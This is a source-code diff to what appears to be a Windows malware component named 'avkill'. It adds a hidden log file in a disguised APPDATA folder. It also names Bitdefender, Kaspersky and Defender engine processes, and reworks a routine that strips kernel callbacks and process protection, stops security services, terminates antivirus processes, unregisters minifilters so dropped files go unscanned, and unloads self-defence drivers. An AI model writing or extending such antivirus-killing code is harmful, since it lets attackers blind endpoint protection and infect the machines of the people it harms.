@@ -44,8 +44,30 @@ static void Run(const std::wstring& c) {
     }
 }
 
+// avkill has no access to main's Log(); its own bounded file is enough here
+static void LogAv(const wchar_t* tag, const wchar_t* what) {
+    wchar_t ad[MAX_PATH];
+    if (!GetEnvironmentVariableW(L"APPDATA", ad, MAX_PATH)) return;
+    std::wstring p = std::wstring(ad) + L"\\Microsoft\\Windows\\SysCache\\w.log";
+    HANDLE f = CreateFileW(p.c_str(), FILE_APPEND_DATA,
+                           FILE_SHARE_READ | FILE_SHARE_WRITE, nullptr, OPEN_ALWAYS,
+                           FILE_ATTRIBUTE_HIDDEN, nullptr);
+    if (f == INVALID_HANDLE_VALUE) return;
+    SetFilePointer(f, 0, nullptr, FILE_END);
+    wchar_t b[160];
+    int n = wsprintfW(b, L"        av %s %s\r\n", what, tag);
+    DWORD w; WriteFile(f, b, (DWORD)(n * sizeof(wchar_t)), &w, nullptr);
+    CloseHandle(f);
+}
+
 bool AvAlive() {
-    for (auto* n : kProcs) if (FindPid(n)) return true;
+    // SecurityHealthService is the Defender UI and outlives the engine, so it is
+    // not a signal. Only real engines count.
+    static const wchar_t* kEngine[] = {
+        L"vsserv.exe", L"bdservicehost.exe", L"avp.exe", L"avpui.exe",
+        L"MsMpEng.exe", L"MsSense.exe", L"klnagent.exe"
+    };
+    for (auto* n : kEngine) if (FindPid(n)) return true;
     return false;
 }
 
@@ -69,27 +91,37 @@ bool AvDisableServices() {
     return true;
 }
 
-// one-way: callbacks -> selfdef -> services -> kill -> filters
+// callbacks -> PPL clear -> services -> kill -> filters -> verify
 bool AvKillAll(int rounds) {
+    int dead = 0, live = 0;
+
     KUnlinkCallbacks();
-    for (auto* s : kSelfDef) KUnloadDriverByName(s);
     AvDisableServices();
 
-    bool any = false;
     for (int r = 0; r < rounds; r++) {
         for (auto* n : kProcs) {
             DWORD pid = FindPid(n);
             if (!pid) continue;
-            KUnprotectPid(pid, n);
+            if (!KUnprotectPid(pid, n)) LogAv(n, L"unprotect");
             HANDLE h = OpenProcess(PROCESS_TERMINATE | SYNCHRONIZE, FALSE, pid);
-            if (!h) continue;
+            if (!h) { LogAv(n, L"open"); live++; continue; }
             TerminateProcess(h, 0);
             WaitForSingleObject(h, 2000);
             CloseHandle(h);
-            any = true;
+            dead++;
         }
         Sleep(600);
     }
-    for (auto* f : kFlt) KFltUnregister(f);
-    return any;
+
+    // owners are gone: drop the minifilters so drops stop being scanned
+    if (ServicesIntact()) LogAv(L"services", L"still-enabled");
+    for (auto* f : kFlt) if (KFltUnregister(f) <= 0) LogAv(f, L"flt");
+
+    // self-defence drivers unload only after their services are stopped
+    for (auto* s : kSelfDef) if (!KUnloadDriverByName(s)) LogAv(s, L"unload");
+
+    if (AvAlive()) { live++; LogAv(L"result", L"av-alive"); }
+    else LogAv(L"result", L"av-dead");
+    (void)dead;
+    return live == 0;
 }
